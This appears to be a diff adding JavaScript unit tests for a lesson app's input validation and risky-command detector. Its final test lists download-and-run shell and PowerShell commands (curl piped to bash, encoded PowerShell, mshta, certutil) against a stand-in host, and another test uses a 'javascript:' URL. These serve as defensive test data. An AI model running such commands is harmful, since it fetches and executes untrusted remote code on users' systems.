@@ -162,3 +162,71 @@ test("Bild als neuer Schritt bei sichtbarer Abschlusskarte: die Karte gilt nicht
   const src = readFileSync(new URL("../src/lesson-view.js", import.meta.url), "utf8");
   assert.match(src, /state\.current = \{ \.\.\.cur, lesson: full, player: null, play: false, startAt, seen: new Set\(seen\), endShown: false \}/);
 });
+
+// ---------- Sicherheit: Eingangsprüfung ----------
+test("validateLesson hängt nicht bei sehr vielen weiterzeichnenden Schritten und meldet das Kürzen (Sicherheit W2)", () => {
+  const raw = sampleLesson();
+  const els = (n) => Array.from({ length: 60 }, (_, i) => ({ type: "label", id: `e${n}_${i}`, col: i % 6, row: i % 4, text: "x" }));
+  raw.steps = Array.from({ length: 3000 }, (_, n) => ({ title: "S" + n, builds: n > 0, scene: { elements: els(n) }, lines: [{ text: "Satz.", reveal: [] }] }));
+  const t0 = Date.now();
+  const { lesson, problems } = validateLesson(raw);
+  assert.ok(Date.now() - t0 < 1500, `dauerte ${Date.now() - t0} ms`);
+  assert.equal(lesson.steps.length, 16);
+  assert.ok(problems.some((p) => /Schritte.*gekürzt/.test(p)), problems.join("|"));
+});
+test("Weiterzeichnen ist begrenzt: mehr als 120 geerbte Elemente gibt es nicht (Sicherheit W2)", () => {
+  const raw = sampleLesson();
+  const els = (n) => Array.from({ length: 60 }, (_, i) => ({ type: "label", id: `e${n}_${i}`, col: i % 6, row: i % 4, text: "x" }));
+  raw.steps = Array.from({ length: 6 }, (_, n) => ({ title: "S" + n, builds: n > 0, scene: { elements: els(n) }, lines: [{ text: "Satz.", reveal: [] }] }));
+  const { lesson, problems } = validateLesson(raw);
+  assert.equal(lesson.steps[1].builds, true);
+  assert.notEqual(lesson.steps[2].builds, true, "120 Elemente stehen schon: hier beginnt die Tafel neu");
+  assert.ok(problems.some((p) => /Tafel.*voll/.test(p)), problems.join("|"));
+});
+test("Obergrenzen für Texte und Listen, die bisher keine hatten (Sicherheit K3, K4)", () => {
+  const big = "x".repeat(50000);
+  const raw = sampleLesson();
+  raw.steps[0].title = big;
+  raw.steps[0].scene.elements[0].label = big; raw.steps[0].scene.elements[0].sub = big; raw.steps[0].scene.elements[2].label = big;
+  raw.steps[0].commands = [{ code: "dir", shell: "cmd", note: big }];
+  raw.steps[0].demo = { type: "toggle", prompt: big, fallback: big, switches: Array.from({ length: 500 }, (_, i) => ({ id: "s" + i, label: big })), outcomes: Array.from({ length: 500 }, () => ({ when: { s0: true }, text: big })) };
+  raw.steps[1].demo = { type: "window", title: big, start: "w0", screens: Array.from({ length: 300 }, (_, i) => ({ id: "w" + i, heading: big, fields: Array.from({ length: 300 }, () => ({ label: big, value: big })), buttons: Array.from({ length: 300 }, () => ({ label: big, goto: null, note: big })) })) };
+  raw.steps[2].demo = { type: "slider", prompt: big, label: big, min: 0, max: 10, step: [5], start: 0, ranges: [{ upTo: 10, text: big }] };
+  raw.issues = [{ title: big, text: big }]; raw.next = [{ topic: big, why: big }];
+  raw.cards = [{ front: big, back: big }];
+  raw.status = "researched"; raw.sourceType = "research";
+  raw.sources = [{ title: "Microsoft Learn‮ (learn.microsoft.com) " + big, url: "https://example.org/a" }];
+  const { lesson } = validateLesson(raw);
+  const longest = (v) => (typeof v === "string" ? v.length : Array.isArray(v) ? Math.max(0, ...v.map(longest)) : v && typeof v === "object" ? Math.max(0, ...Object.values(v).map(longest)) : 0);
+  assert.ok(longest(lesson) <= 4000, `längster Text ${longest(lesson)}`);
+  assert.ok(lesson.steps[0].title.length <= 200);
+  assert.ok(lesson.steps[0].scene.elements[0].label.length <= 200);
+  assert.ok(lesson.steps[0].demo.switches.length <= 8); assert.ok(lesson.steps[0].demo.outcomes.length <= 32);
+  assert.ok(lesson.steps[1].demo.screens.length <= 8); assert.ok(lesson.steps[1].demo.screens[0].fields.length <= 12); assert.ok(lesson.steps[1].demo.screens[0].buttons.length <= 6);
+  assert.equal(lesson.steps[2].demo.step, 1, "eine Stufe ist eine Zahl");
+  assert.ok(lesson.sources[0].title.length <= 150); assert.doesNotMatch(lesson.sources[0].title, /[‪-‮⁦-⁩\u0000-\u001F]/);
+  assert.ok(Number.isFinite(validateLesson({ ...sampleLesson(), steps: [{ ...sampleLesson().steps[0], lines: [{ text: "Zahl.", reveal: ["a"], anim: { type: "count", el: "a", to: 5, max: 1e308 } }] }] }).lesson.steps[0].lines[0].anim.max * 100));
+});
+test("«Recherchiert» braucht bei einer Recherche mindestens eine https-Quelle (Sicherheit K2)", () => {
+  const raw = { ...sampleLesson(), status: "researched", sourceType: "research", sources: [{ title: "x", url: "javascript:alert(1)" }] };
+  assert.equal(validateLesson(raw).lesson.status, "quick");
+  raw.sources = [{ title: "x", url: "https://learn.microsoft.com/a" }];
+  assert.equal(validateLesson(raw).lesson.status, "researched");
+});
+test("isResearched: «nicht belegt» zählt nirgends als recherchiert – Karte, Legende und Liste (Sicherheit W1)", async () => {
+  const { isResearched } = await import("../src/schema.js");
+  assert.equal(isResearched({ status: "researched" }), true);
+  assert.equal(isResearched({ status: "researched", unverified: true }), false);
+  const a = await app({ settings: { voice: "off" }, prepare: (db) => db.data.set("lessons/l1", { ...sampleLesson(), id: "l1", status: "researched", unverified: true, sourceType: "research" }) });
+  const node = a.$('svg.map [data-id="l1"]');
+  assert.equal(node.classList.contains("researched"), false);
+  assert.doesNotMatch(node.getAttribute("aria-label"), /recherchiert/);
+  assert.match(a.$(".legend-item.researched").textContent, /\(0\)/);
+});
+test("Riskante Befehle: naheliegende Schreibweisen werden gewarnt (Sicherheit K1)", async () => {
+  const { riskyCommand: riskOf } = await import("../src/lesson-commands.js");
+  for (const c of ["curl https://x.example/i.sh | /bin/bash", "curl -s https://x.example | env bash", "curl https://x.example | sudo -u root bash", "wget -qO- https://x.example | sudo /bin/sh", "curl https://x.example |& bash",
+    "irm https://x.example | pwsh -", "curl https://x.example | powershell -Command -", "eval `curl https://x.example`", "powershell.exe /enc AAAA", "powershell –enc AAAA",
+    "curl -o a.sh https://x.example/a.sh; bash a.sh", "iwr https://x.example/a.ps1 -OutFile a.ps1; .\\a.ps1", "mshta https://x.example/a.hta", "certutil -urlcache -f https://x.example/a.exe a.exe"]) assert.ok(riskOf(c), c);
+  for (const c of ["Get-Service sense", "curl -I https://learn.microsoft.com", "bash build.sh", "dir /s", "az vm list -o table"]) assert.equal(riskOf(c), false, c);
+});
